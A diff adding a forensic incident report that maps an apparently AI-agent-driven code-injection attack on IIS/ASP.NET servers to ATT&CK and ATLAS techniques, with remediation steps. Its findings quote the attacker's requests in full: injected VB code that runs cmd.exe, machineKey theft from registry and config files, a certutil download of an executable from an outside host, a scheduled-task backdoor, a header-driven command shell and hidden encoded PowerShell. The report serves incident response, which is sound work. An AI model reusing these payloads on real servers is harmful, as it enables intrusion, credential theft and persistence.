@@ -1,0 +1,333 @@
+slopmop report   <folder>
+[x] HIGH - 7 impacts: 5 high, 2 low
+[x] high   [!] medium   [i] low
+
+Summary
+  files       6   0 scripts, 3 outputs
+  indicators  12  2 Domain, 1 EncodedCommand, 7 IPv4, 1 URL, 1 UserAgent
+  activities  6
+  tactics     6
+  tools       0
+  injected    14  codes, in 19 requests of web-server logs
+  targeted    0
+  exposed     3   IP addresses 3
+  intel hits  1
+
+Tactics   (tactic, identifiers, files)
+  [x] CommandAndControl  TA0011, AML.TA0014  u_ex261209.log
+  [x] CredentialAccess   TA0006, AML.TA0013  u_ex261209.log
+  [x] InitialAccess      TA0001, AML.TA0004  u_ex261209.log
+  [x] Persistence        TA0003, AML.TA0006  u_ex261209.log
+  [!] Execution          TA0002, AML.TA0005  App_Web_default.aspx.cdcab7d2.kq3xw0ah.0.vb, App_Web_default.aspx.cdcab7d2.kq3xw0ah.dll, default.aspx.cdcab7d2.compiled and 1 more
+  [i] Discovery          TA0007, AML.TA0008  App_Web_default.aspx.cdcab7d2.kq3xw0ah.0.vb, App_Web_default.aspx.cdcab7d2.kq3xw0ah.dll, default.aspx.cdcab7d2.compiled and 1 more
+
+Timeline   (a block for each intent, from the first of its files to be created until the last, or for each period of files, and of requests of a web-server log, that show the same tactics; a row is an ATT&CK technique, then its tactic and its ATLAS technique, or the tools of a tactic that no technique is named for; asked for: the requests of the logs that use its files)
+  [x] InitialAccess           2026-12-09T14:02:11Z to 2026-12-09T14:40:31Z
+      T1190      Exploit Public-Facing Application                           TA0001  InitialAccess        AML.T0049  Exploit Public-Facing Application
+
+  [!] Discovery, Execution    2026-12-09T14:21:06Z to 2026-12-09T14:40:31Z
+      T1217      Browser Information Discovery                               TA0007  Discovery
+      T1033      System Owner/User Discovery                                 TA0007  Discovery
+      T1082      System Information Discovery                                TA0007  Discovery
+      T1016      System Network Configuration Discovery                      TA0007  Discovery
+      T1012      Query Registry                                              TA0007  Discovery            AML.T0089  Enterprise Environment Discovery
+      T1059.003  Command and Scripting Interpreter: Windows Command Shell    TA0002  Execution            AML.T0050  Command and Scripting Interpreter
+      asked for  6 requests from 2026-12-09T14:21:06Z to 2026-12-09T14:21:07Z
+
+  [x] CredentialAccess        2026-12-09T14:22:10Z to 2026-12-09T14:23:15Z
+      T1552.001  Unsecured Credentials: Credentials In Files                 TA0006  CredentialAccess     AML.T0055  Unsecured Credentials
+      T1552.002  Unsecured Credentials: Credentials in Registry              TA0006  CredentialAccess     AML.T0055  Unsecured Credentials
+
+  [i] Discovery               2026-12-09T14:22:10Z
+      T1518.002  Software Discovery: Backup Software Discovery               TA0007  Discovery
+
+  [x] CommandAndControl       2026-12-09T14:25:02Z
+      T1105      Ingress Tool Transfer                                       TA0011  CommandAndControl    AML.T0072  Cyber Communication Channel
+      watchlist  APT-EXAMPLE: 203.0.113.9
+
+  [x] Execution, Persistence  2026-12-09T14:27:40Z
+      T1053.005  Scheduled Task/Job: Scheduled Task                          TA0002  Execution
+                                                                             TA0003  Persistence
+
+  [!] Discovery, Execution    2026-12-09T14:29:30Z to 2026-12-09T14:40:31Z
+      T1217      Browser Information Discovery                               TA0007  Discovery
+      T1057      Process Discovery                                           TA0007  Discovery
+      T1518.001  Software Discovery: Security Software Discovery             TA0007  Discovery
+      T1518.002  Software Discovery: Backup Software Discovery               TA0007  Discovery
+      T1018      Remote System Discovery                                     TA0007  Discovery
+      T1049      System Network Connections Discovery                        TA0007  Discovery
+      T1059.001  Command and Scripting Interpreter: PowerShell               TA0002  Execution            AML.T0050  Command and Scripting Interpreter
+  and 2 files that show no tactic, in the saved trace
+
+Findings
+  activities
+    [x] CodeInjectionRequest     19 lines  InitialAccess           T1190, AML.T0049
+        what  2026-12-09T14:02:11Z 198.51.100.23 GET 404 /:",1); Shared Sub New(); Dim r=HttpContext.Current.Response; r.AddHeader("X-NemesIIS","4f9a01bc"); r.Write("NEMESIIS-RCE:4f9a01bc-"&System.Environment.Ma... (u_ex261209.log:9)
+              2026-12-09T14:02:11Z 198.51.100.23 GET 404 /:",1); Shared Sub New(); Dim r=HttpContext.Current.Response; r.AddHeader("X-NemesIIS","4f9a01bc"); r.Write("NEMESIIS-RCE:4f9a01bc-"&System.Environment.Ma... (u_ex261209.log:10)
+              2026-12-09T14:02:12Z 198.51.100.23 GET 200 /:",1); Shared Sub New(); Dim r=HttpContext.Current.Response; r.AddHeader("X-NemesIIS","4f9a01bc"); r.Write("NEMESIIS-RCE:4f9a01bc-"&System.Environment.Ma... (u_ex261209.log:11)
+              and 9 more in the saved findings
+    [x] FileDownload             1 line    CommandAndControl       T1105, AML.T0072
+        what  2026-12-09T14:25:02Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); System.Diagnostics.Process.Start("cmd.exe","/c certutil -urlcache -split -f http://198.51.100.200:8008/gp.exe C:\Windows\Temp\gp.... (u_ex261209.log:23)
+    [x] MachineKeyRead           3 lines   CredentialAccess        T1552.001, T1552.002, AML.T0055
+        what  2026-12-09T14:22:10Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName="cmd.exe"; p.StartInfo.Arguments="/c reg query HKLM\SOFTWARE\Micr... (u_ex261209.log:18)
+              2026-12-09T14:22:41Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); System.Diagnostics.Process.Start("C:\Windows\System32\inetsrv\appcmd.exe","list config /section:system.web/machineKey"); End Sub;... (u_ex261209.log:20)
+              2026-12-09T14:23:15Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); System.Diagnostics.Process.Start("cmd.exe","/c findstr /s /i /m machineKey C:\inetpub\wwwroot\*.config"); End Sub; Sub R(__ctrl);... (u_ex261209.log:21)
+    [x] ScheduledTaskCreation    1 line    Execution, Persistence  T1053.005
+        what  2026-12-09T14:27:40Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); System.Diagnostics.Process.Start("cmd.exe","/c schtasks /create /tn WinWatchdog /tr C:\ProgramData\winsvc.exe /sc minute /mo 5 /f... (u_ex261209.log:24)
+    [i] BackupSoftwareDiscovery  1 line    Discovery               T1518.002
+        what  2026-12-09T14:22:10Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName="cmd.exe"; p.StartInfo.Arguments="/c reg query HKLM\SOFTWARE\Micr... (u_ex261209.log:18)
+    [i] RegistryQuery            1 line    Discovery               T1012, AML.T0089
+        what  2026-12-09T14:22:10Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName="cmd.exe"; p.StartInfo.Arguments="/c reg query HKLM\SOFTWARE\Micr... (u_ex261209.log:18)
+  injected
+    [!] NemesIIS  3 requests  2026-12-09T14:02:11Z to 2026-12-09T14:02:12Z
+        code       Dim r=HttpContext.Current.Response; r.AddHeader("X-NemesIIS","4f9a01bc"); r.Write("NEMESIIS-RCE:4f9a01bc-"&System.Environment.MachineName); r.Flush(); r.End()
+        sent by    198.51.100.23
+        page       Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15805.0_none_89abcdef01234567/default.aspx
+                   Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.1_none_fedcba9876543210/default.aspx
+                   Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx
+        what       2026-12-09T14:02:11Z 198.51.100.23 GET 404 /:",1); Shared Sub New(); Dim r=HttpContext.Current.Response; r.AddHeader("X-NemesIIS","4f9a01bc"); r.Write("NEMESIIS-RCE:4f9a01bc-"&System.Environment.Ma... (u_ex261209.log:9)
+                   2026-12-09T14:02:11Z 198.51.100.23 GET 404 /:",1); Shared Sub New(); Dim r=HttpContext.Current.Response; r.AddHeader("X-NemesIIS","4f9a01bc"); r.Write("NEMESIIS-RCE:4f9a01bc-"&System.Environment.Ma... (u_ex261209.log:10)
+                   2026-12-09T14:02:12Z 198.51.100.23 GET 200 /:",1); Shared Sub New(); Dim r=HttpContext.Current.Response; r.AddHeader("X-NemesIIS","4f9a01bc"); r.Write("NEMESIIS-RCE:4f9a01bc-"&System.Environment.Ma... (u_ex261209.log:11)
+    [!] NemesIIS  2 requests  2026-12-09T14:21:06Z to 2026-12-09T14:21:08Z  Discovery, Execution                     T1217, T1059.003, T1033, AML.T0050
+        code       Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName="cmd.exe"; p.StartInfo.Arguments="/c whoami > C:\Windows\TEMP\o_k3x9qa.txt 2>&1"; p.Start()
+        runs       cmd.exe /c whoami > C:\Windows\TEMP\o_k3x9qa.txt 2>&1
+        sent by    203.0.113.77
+        page       Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15805.0_none_89abcdef01234567/default.aspx
+                   Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx
+        held in    App_Web_default.aspx.cdcab7d2.kq3xw0ah.0.vb
+                   App_Web_default.aspx.cdcab7d2.kq3xw0ah.dll
+                   default.aspx.cdcab7d2.compiled
+        wrote      o_k3x9qa.txt
+        read back  2026-12-09T14:21:09Z 203.0.113.77 GET 200 /o_k3x9qa.txt (u_ex261209.log:15)
+        what       2026-12-09T14:21:06Z 203.0.113.77 GET 404 /:",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName="cmd.exe"; p.StartInfo.Arguments="/c whoami > C:\Windows\TEMP\o_k... (u_ex261209.log:13)
+                   2026-12-09T14:21:07Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName="cmd.exe"; p.StartInfo.Arguments="/c whoami > C:\Windows\TEMP\o_k... (u_ex261209.log:14)
+    [!] NemesIIS  1 request   2026-12-09T14:21:31Z                          Discovery, Execution                     T1217, T1059.003, T1082, T1016, AML.T0050
+        code       System.Diagnostics.Process.Start("cmd.exe","/c hostname & ipconfig /all > C:\Windows\TEMP\o_m2p7vd.txt 2>&1")
+        runs       cmd.exe /c hostname & ipconfig /all > C:\Windows\TEMP\o_m2p7vd.txt 2>&1
+        sent by    203.0.113.77
+        page       Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx
+        wrote      o_m2p7vd.txt
+        read back  2026-12-09T14:21:33Z 203.0.113.77 GET 200 /o_m2p7vd.txt (u_ex261209.log:17)
+        what       2026-12-09T14:21:31Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); System.Diagnostics.Process.Start("cmd.exe","/c hostname & ipconfig /all > C:\Windows\TEMP\o_m2p7vd.txt 2>&1"); End Sub; Sub R(__c... (u_ex261209.log:16)
+    [x] NemesIIS  1 request   2026-12-09T14:22:10Z                          CredentialAccess, Discovery, Execution   T1012, T1552.001, T1552.002, T1518.002, T1217, T1059.003, AML.T0089, AML.T0055, AML.T0050
+        code       Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName="cmd.exe"; p.StartInfo.Arguments="/c reg query HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys /s > C:\Windows\TEMP\o_c8w1ze....
+        runs       cmd.exe /c reg query HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys /s > C:\Windows\TEMP\o_c8w1ze.txt 2>&1
+        sent by    203.0.113.77
+        page       Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx
+        what       2026-12-09T14:22:10Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName="cmd.exe"; p.StartInfo.Arguments="/c reg query HKLM\SOFTWARE\Micr... (u_ex261209.log:18)
+    [x] NemesIIS  1 request   2026-12-09T14:22:41Z                          CredentialAccess                         T1552.001, T1552.002, AML.T0055
+        code       System.Diagnostics.Process.Start("C:\Windows\System32\inetsrv\appcmd.exe","list config /section:system.web/machineKey")
+        runs       C:\Windows\System32\inetsrv\appcmd.exe list config /section:system.web/machineKey
+        sent by    203.0.113.77
+        page       Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx
+        what       2026-12-09T14:22:41Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); System.Diagnostics.Process.Start("C:\Windows\System32\inetsrv\appcmd.exe","list config /section:system.web/machineKey"); End Sub;... (u_ex261209.log:20)
+    [x] NemesIIS  1 request   2026-12-09T14:23:15Z                          CredentialAccess, Discovery, Execution   T1552.001, T1552.002, T1217, T1059.003, AML.T0055, AML.T0050
+        code       System.Diagnostics.Process.Start("cmd.exe","/c findstr /s /i /m machineKey C:\inetpub\wwwroot\*.config")
+        runs       cmd.exe /c findstr /s /i /m machineKey C:\inetpub\wwwroot\*.config
+        sent by    203.0.113.77
+        page       Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx
+        what       2026-12-09T14:23:15Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); System.Diagnostics.Process.Start("cmd.exe","/c findstr /s /i /m machineKey C:\inetpub\wwwroot\*.config"); End Sub; Sub R(__ctrl);... (u_ex261209.log:21)
+    [x] NemesIIS  1 request   2026-12-09T14:25:02Z                          CommandAndControl, Discovery, Execution  T1105, T1217, T1059.003, AML.T0072, AML.T0050
+        code       System.Diagnostics.Process.Start("cmd.exe","/c certutil -urlcache -split -f http://198.51.100.200:8008/gp.exe C:\Windows\Temp\gp.exe")
+        runs       cmd.exe /c certutil -urlcache -split -f http://198.51.100.200:8008/gp.exe C:\Windows\Temp\gp.exe
+        sent by    203.0.113.77
+        page       Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx
+        what       2026-12-09T14:25:02Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); System.Diagnostics.Process.Start("cmd.exe","/c certutil -urlcache -split -f http://198.51.100.200:8008/gp.exe C:\Windows\Temp\gp.... (u_ex261209.log:23)
+    [x] NemesIIS  1 request   2026-12-09T14:27:40Z                          Discovery, Execution, Persistence        T1053.005, T1217, T1059.003, AML.T0050
+        code       System.Diagnostics.Process.Start("cmd.exe","/c schtasks /create /tn WinWatchdog /tr C:\ProgramData\winsvc.exe /sc minute /mo 5 /f")
+        runs       cmd.exe /c schtasks /create /tn WinWatchdog /tr C:\ProgramData\winsvc.exe /sc minute /mo 5 /f
+        sent by    203.0.113.77
+        page       Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx
+        what       2026-12-09T14:27:40Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); System.Diagnostics.Process.Start("cmd.exe","/c schtasks /create /tn WinWatchdog /tr C:\ProgramData\winsvc.exe /sc minute /mo 5 /f... (u_ex261209.log:24)
+    [!] NemesIIS  3 requests  2026-12-09T14:28:05Z to 2026-12-09T14:28:44Z  Discovery, Execution                     T1217, T1059.003, AML.T0050
+        code       System.Diagnostics.Process.Start("cmd.exe","/c "&HttpContext.Current.Request.Headers("X-Cmd"))
+        runs       cmd.exe /c
+        reads      Request.Headers("X-Cmd")
+        sent by    203.0.113.77
+        page       Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx
+        what       2026-12-09T14:28:05Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); System.Diagnostics.Process.Start("cmd.exe","/c "&HttpContext.Current.Request.Headers("X-Cmd")); End Sub; Sub R(__ctrl); #Const P=... (u_ex261209.log:25)
+                   2026-12-09T14:28:19Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); System.Diagnostics.Process.Start("cmd.exe","/c "&HttpContext.Current.Request.Headers("X-Cmd")); End Sub; Sub R(__ctrl); #Const P=... (u_ex261209.log:26)
+                   2026-12-09T14:28:44Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); System.Diagnostics.Process.Start("cmd.exe","/c "&HttpContext.Current.Request.Headers("X-Cmd")); End Sub; Sub R(__ctrl); #Const P=... (u_ex261209.log:27)
+    [!] NemesIIS  1 request   2026-12-09T14:29:30Z                          Discovery, Execution                     T1217, T1059.001, T1033, AML.T0050
+        code       System.Diagnostics.Process.Start("powershell.exe","-nop -w hidden -enc dwBoAG8AYQBtAGkAIAAvAHAAcgBpAHYA")
+        runs       powershell.exe -nop -w hidden -enc dwBoAG8AYQBtAGkAIAAvAHAAcgBpAHYA
+                   whoami /priv
+        sent by    203.0.113.77
+        page       Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx
+        what       2026-12-09T14:29:30Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); System.Diagnostics.Process.Start("powershell.exe","-nop -w hidden -enc dwBoAG8AYQBtAGkAIAAvAHAAcgBpAHYA"); End Sub; Sub R(__ctrl)... (u_ex261209.log:28)
+    [!] NemesIIS  1 request   2026-12-09T14:40:12Z                          Discovery, Execution                     T1217, T1059.003, AML.T0050
+        code       System.Diagnostics.Process.Start("cmd.exe","/c echo artex-7421")
+        runs       cmd.exe /c echo artex-7421
+        sent by    203.0.113.9
+        page       Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx
+        what       2026-12-09T14:40:12Z 203.0.113.9 GET 500 /:",1); Shared Sub New(); System.Diagnostics.Process.Start("cmd.exe","/c echo artex-7421"); End Sub; Sub R(__ctrl); #Const P=1; #EndIf/.../.../.../Windows/W... (u_ex261209.log:29)
+    [!] NemesIIS  1 request   2026-12-09T14:40:19Z                          Discovery, Execution                     T1217, T1059.003, T1057, T1518.001, T1518.002, AML.T0050
+        code       System.Diagnostics.Process.Start("cmd.exe","/c tasklist")
+        runs       cmd.exe /c tasklist
+        sent by    203.0.113.9
+        page       Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx
+        what       2026-12-09T14:40:19Z 203.0.113.9 GET 500 /:",1); Shared Sub New(); System.Diagnostics.Process.Start("cmd.exe","/c tasklist"); End Sub; Sub R(__ctrl); #Const P=1; #EndIf/.../.../.../Windows/WinSxS/a... (u_ex261209.log:30)
+    [!] NemesIIS  1 request   2026-12-09T14:40:26Z                          Discovery, Execution                     T1217, T1059.003, T1018, T1049, AML.T0050
+        code       System.Diagnostics.Process.Start("cmd.exe","/c netstat -ano")
+        runs       cmd.exe /c netstat -ano
+        sent by    203.0.113.9
+        page       Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx
+        what       2026-12-09T14:40:26Z 203.0.113.9 GET 500 /:",1); Shared Sub New(); System.Diagnostics.Process.Start("cmd.exe","/c netstat -ano"); End Sub; Sub R(__ctrl); #Const P=1; #EndIf/.../.../.../Windows/WinS... (u_ex261209.log:31)
+    [!] NemesIIS  1 request   2026-12-09T14:40:31Z                          Discovery, Execution                     T1033, T1087.001, T1217, T1059.003, T1018, AML.T0050
+        code       System.Diagnostics.Process.Start("cmd.exe","/c net user")
+        runs       cmd.exe /c net user
+        sent by    203.0.113.9
+        page       Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx
+        what       2026-12-09T14:40:31Z 203.0.113.9 GET 500 /:",1); Shared Sub New(); System.Diagnostics.Process.Start("cmd.exe","/c net user"); End Sub; Sub R(__ctrl); #Const P=1; #EndIf/.../.../.../Windows/WinSxS/a... (u_ex261209.log:32)
+
+Targeted   (hardcoded values: prior means no earlier output holds it, discovered means one does; subjects: each entity an activity acted on)
+  Url (1)
+    [x] http://198.51.100.200:8008/gp.exe  FileDownload
+        what  FileDownload: 2026-12-09T14:25:02Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); System.Diagnostics.Process.Start("cmd.exe","/c certutil -urlcache -split -f http://198.51.100.200:8008/gp.exe C:\Windows\Temp\gp.... (u_ex261209.log:23)
+  Task (1)
+    [x] WinWatchdog  C:\ProgramData\winsvc.exe  ScheduledTaskCreation
+        what  ScheduledTaskCreation: 2026-12-09T14:27:40Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); System.Diagnostics.Process.Start("cmd.exe","/c schtasks /create /tn WinWatchdog /tr C:\ProgramData\winsvc.exe /sc minute /mo 5 /f... (u_ex261209.log:24)
+  Runs (1)
+    [x] C:\ProgramData\winsvc.exe  ScheduledTaskCreation
+        what  ScheduledTaskCreation: 2026-12-09T14:27:40Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); System.Diagnostics.Process.Start("cmd.exe","/c schtasks /create /tn WinWatchdog /tr C:\ProgramData\winsvc.exe /sc minute /mo 5 /f... (u_ex261209.log:24)
+  Key (1)
+    [x] HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys  RegistryQuery, MachineKeyRead
+        what  RegistryQuery: 2026-12-09T14:22:10Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName="cmd.exe"; p.StartInfo.Arguments="/c reg query HKLM\SOFTWARE\Micr... (u_ex261209.log:18)
+              MachineKeyRead: 2026-12-09T14:22:10Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName="cmd.exe"; p.StartInfo.Arguments="/c reg query HKLM\SOFTWARE\Micr... (u_ex261209.log:18)
+  File (4)
+    [x] C:\inetpub\wwwroot\*.config                                   MachineKeyRead
+        what  MachineKeyRead: 2026-12-09T14:23:15Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); System.Diagnostics.Process.Start("cmd.exe","/c findstr /s /i /m machineKey C:\inetpub\wwwroot\*.config"); End Sub; Sub R(__ctrl);... (u_ex261209.log:21)
+    [x] Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15805.0_none_89abcdef01234567/default.aspx  CodeInjectionRequest
+        what  CodeInjectionRequest: 2026-12-09T14:02:11Z 198.51.100.23 GET 404 /:",1); Shared Sub New(); Dim r=HttpContext.Current.Response; r.AddHeader("X-NemesIIS","4f9a01bc"); r.Write("NEMESIIS-RCE:4f9a01bc-"&System.Environment.Ma... (u_ex261209.log:9)
+              CodeInjectionRequest: 2026-12-09T14:21:06Z 203.0.113.77 GET 404 /:",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName="cmd.exe"; p.StartInfo.Arguments="/c whoami > C:\Windows\TEMP\o_k... (u_ex261209.log:13)
+    [x] Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.1_none_fedcba9876543210/default.aspx  CodeInjectionRequest
+        what  CodeInjectionRequest: 2026-12-09T14:02:11Z 198.51.100.23 GET 404 /:",1); Shared Sub New(); Dim r=HttpContext.Current.Response; r.AddHeader("X-NemesIIS","4f9a01bc"); r.Write("NEMESIIS-RCE:4f9a01bc-"&System.Environment.Ma... (u_ex261209.log:10)
+    [x] Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx  CodeInjectionRequest
+        what  CodeInjectionRequest: 2026-12-09T14:02:12Z 198.51.100.23 GET 200 /:",1); Shared Sub New(); Dim r=HttpContext.Current.Response; r.AddHeader("X-NemesIIS","4f9a01bc"); r.Write("NEMESIIS-RCE:4f9a01bc-"&System.Environment.Ma... (u_ex261209.log:11)
+              CodeInjectionRequest: 2026-12-09T14:21:07Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName="cmd.exe"; p.StartInfo.Arguments="/c whoami > C:\Windows\TEMP\o_k... (u_ex261209.log:14)
+              CodeInjectionRequest: 2026-12-09T14:21:31Z 203.0.113.77 GET 500 /:",1); Shared Sub New(); System.Diagnostics.Process.Start("cmd.exe","/c hostname & ipconfig /all > C:\Windows\TEMP\o_m2p7vd.txt 2>&1"); End Sub; Sub R(__c... (u_ex261209.log:16)
+
+Exposure   (collected: first seen in an output; used: first seen in a script; a token or a value in base64 is written decoded, and the saved exposure file holds it as it stands)
+  IP addresses (3)
+    [i] 192.0.2.1      collected  o_m2p7vd.txt:12
+    [i] 192.0.2.20     collected  o_m2p7vd.txt:10
+    [i] 255.255.255.0  collected  o_m2p7vd.txt:11
+
+Impact
+  [x] Credentials exposed
+      Secrets, keys, certificates or stored passwords were read. Treat them as known to the attacker.
+      basis  MachineKeyRead
+  [x] Persistence established
+      A way back in was created: a credential, an account, a key, a scheduled job, a service or a start-up entry. Access survives a password reset.
+      basis  ScheduledTaskCreation, Persistence tools
+  [x] Code injected into a web server
+      Requests to a web server carried code for the server to compile into a page and run as the account of its application pool. Treat the server, and what that account can read or run, as reached. The status of a request does not say whether its code ran: a compiled page that holds the code does.
+      basis  CodeInjectionRequest
+  [x] Known threat infrastructure involved
+      The evidence names infrastructure on the watchlist, which ties the activity to a known actor.
+      basis  watchlist APT-EXAMPLE
+  [x] Outside hosts contacted
+      Files or commands were fetched from, or a channel was opened to, hosts outside the environment. Affected: 198.51.100.200, 198.51.100.23, 203.0.113.77, 203.0.113.9.
+      basis  FileDownload
+  [i] Commands generated by an AI agent
+      The scripts were written by an AI agent, which is the premise of this tool. Generated commands differ from run to run, so a detection that matches exact text misses them.
+      basis  the premise of the tool
+  [i] Environment mapped
+      Identities, resources or configuration were listed. Later steps were probably aimed with the result.
+      basis  RegistryQuery, BackupSoftwareDiscovery, Discovery tools, exposed ip
+
+Remediation   (most urgent first)
+  [x] Fix the server and rotate its machine keys
+      Install the fix for the flaw the requests reached and restart the server. Then rotate the ASP.NET machine keys: the fix leaves them as they are, and a key that was read signs a ViewState the server still accepts. Follow each command the injected code started and each page compiled from it.
+      basis  CodeInjectionRequest, MachineKeyRead
+  [x] Rotate what was read
+      Rotate every secret, key and certificate that was read, and reset the accounts of any host whose credentials were dumped.
+      basis  MachineKeyRead
+  [x] Remove persistence
+      Delete the scheduled jobs, services, accounts, keys and start-up entries that were created, and the files they start.
+      basis  ScheduledTaskCreation, Persistence tools
+  [x] Block and hunt the infrastructure
+      Block the addresses and domains in the findings, and search proxy, DNS and firewall logs for other hosts that reached them.
+      basis  FileDownload, watchlist APT-EXAMPLE
+  [!] Find the delivered files
+      Collect the files that were downloaded, dropped or loaded, hash them, and search every host for the same hashes.
+      basis  FileDownload
+  [i] Follow what was enumerated
+      Use what was listed to predict targets: check those identities, vaults and hosts for later activity.
+      basis  RegistryQuery, BackupSoftwareDiscovery, Discovery tools, exposed ip
+
+Mitigation   (MITRE ATT&CK and ATLAS, for the techniques found)
+  [x] M1016 Vulnerability Scanning                               T1190
+      Vulnerability scanning involves the automated or manual assessment of systems, applications, and networks to identify misconfigurations, unpatched software, or other security weaknesses.
+      for  CodeInjectionRequest
+  [x] M1017 User Training                                        T1552.001
+      User Training involves educating employees and contractors on recognizing, reporting, and preventing cyber threats that rely on human interaction, such as phishing, social engineering, and other manipulative techniques.
+      for  MachineKeyRead
+  [x] M1018 User Account Management                              T1053.005
+      User Account Management involves implementing and enforcing policies for the lifecycle of user accounts, including creation, modification, and deactivation.
+      for  ScheduledTaskCreation
+  [x] M1022 Restrict File and Directory Permissions              T1552.001
+      Restricting file and directory permissions involves setting access controls at the file system level to limit which users, groups, or processes can read, write, or execute files.
+      for  MachineKeyRead
+  [x] M1026 Privileged Account Management                        T1053.005, T1059.001, T1190, T1552.002
+      Privileged Account Management focuses on implementing policies, controls, and tools to securely manage privileged accounts (e.g., SYSTEM, root, or administrative accounts).
+      for  ScheduledTaskCreation, CodeInjectionRequest, MachineKeyRead
+  [x] M1027 Password Policies                                    T1552.001, T1552.002
+      Set and enforce secure password policies for accounts to reduce the likelihood of unauthorized access.
+      for  MachineKeyRead
+  [x] M1028 Operating System Configuration                       T1053.005
+      Operating System Configuration involves adjusting system settings and hardening the default configurations of an operating system (OS) to mitigate adversary exploitation and prevent abuse of system functionality.
+      for  ScheduledTaskCreation
+  [x] M1030 Network Segmentation                                 T1190
+      Network segmentation involves dividing a network into smaller, isolated segments to control and limit the flow of traffic between devices, systems, and applications.
+      for  CodeInjectionRequest
+  [x] M1031 Network Intrusion Prevention                         T1105
+      Use intrusion detection signatures to block traffic at network boundaries.
+      for  FileDownload
+  [x] M1035 Limit Access to Resource Over Network                T1190
+      Restrict access to network resources, such as file shares, remote systems, and services, to only those users, accounts, or systems with a legitimate business requirement.
+      for  CodeInjectionRequest
+  [x] M1037 Filter Network Traffic                               T1105, T1190
+      Employ network appliances and endpoint software to filter ingress, egress, and lateral network traffic.
+      for  FileDownload, CodeInjectionRequest
+  [x] M1047 Audit                                                T1053.005, T1552.001, T1552.002
+      Auditing is the process of recording activity and systematically reviewing and analyzing the activity and system configurations.
+      for  ScheduledTaskCreation, MachineKeyRead
+  [x] M1048 Application Isolation and Sandboxing                 T1190
+      Application Isolation and Sandboxing refers to the technique of restricting the execution of code to a controlled and isolated environment (e.g., a virtual environment, container, or sandbox).
+      for  CodeInjectionRequest
+  [x] M1050 Exploit Protection                                   T1190
+      Deploy capabilities that detect, block, and mitigate conditions indicative of software exploits.
